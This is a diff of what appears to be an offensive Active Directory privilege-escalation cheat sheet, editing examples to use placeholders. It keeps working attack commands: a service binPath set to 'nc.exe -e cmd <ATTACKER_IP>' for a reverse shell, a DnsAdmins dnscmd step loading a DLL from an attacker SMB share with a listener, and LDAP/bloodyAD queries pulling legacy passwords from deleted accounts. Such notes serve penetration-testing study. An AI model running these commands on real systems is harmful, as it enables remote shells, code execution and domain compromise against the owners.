@@ -14,8 +14,7 @@ net group "Server Operators" /domain
 Exploit:
 
 ```cmd
-# Modify binPath to execute reverse shell
-sc.exe config VMTools binPath="C:\Users\test\Documents\nc.exe -e cmd <ATTACKER_IP> 443"
+sc.exe config VMTools binPath="C:\Users\<USERNAME>\Documents\nc.exe -e cmd <ATTACKER_IP> 443"
 sc.exe stop VMTools
 sc.exe start VMTools
 ```
@@ -43,14 +42,18 @@ impacket-smbserver smbFolder $(pwd) -smb2support
 rlwrap -cAr nc -nlvp 443
 ```
 
+Configure DNS to load the DLL and restart the service:
+
 ```cmd
-# 4. Configure DNS to load DLL and restart service
 dnscmd.exe /config /serverlevelplugindll \\<ATTACKER_IP>\smbFolder\pwn.dll
 sc.exe stop dns
 sc.exe start dns
+```
 
-# Cleanup
-dnscmd dc01 /config /serverlevelplugindll 0
+Cleanup:
+
+```cmd
+dnscmd <DC_HOST> /config /serverlevelplugindll 0
 sc.exe stop dns
 sc.exe start dns
 ```
@@ -69,17 +72,17 @@ Get-ADObject -Filter {Deleted -eq $true -and ObjectClass -eq "user"} -IncludeDel
   Select-Object Name, Description, cascadeLegacyPwd, sAMAccountName
 
 # Restore a deleted user
-Restore-ADObject -Identity "CN=oldadmin\0ADEL:<GUID>,CN=Deleted Objects,DC=corp,DC=local"
+Restore-ADObject -Identity "CN=<DELETED_ACCOUNT>\0ADEL:<GUID>,CN=Deleted Objects,DC=<DOMAIN>,DC=<TLD>"
 ```
 
 ```bash
 # Linux (ldapsearch with LDAP_SHOW_DELETED_OID control)
-ldapsearch -x -H ldap://<DC_IP> -D 'john@corp.local' -w 'Password123' \
-  -b 'CN=Deleted Objects,DC=corp,DC=local' \
+ldapsearch -x -H ldap://<DC_IP> -D '<USERNAME>@<DOMAIN>' -w '<PASSWORD>' \
+  -b 'CN=Deleted Objects,DC=<DOMAIN>,DC=<TLD>' \
   -E '!1.2.840.113556.1.4.417' \
   "(isDeleted=TRUE)" sAMAccountName description cascadeLegacyPwd
 
 # bloodyAD
-bloodyAD -u john -p Password123 -d corp.local --host <DC_IP> \
-  get object "CN=Deleted Objects,DC=corp,DC=local" --attr *
+bloodyAD -u '<USERNAME>' -p '<PASSWORD>' -d '<DOMAIN>' --host <DC_IP> \
+  get object "CN=Deleted Objects,DC=<DOMAIN>,DC=<TLD>" --attr *
 ```
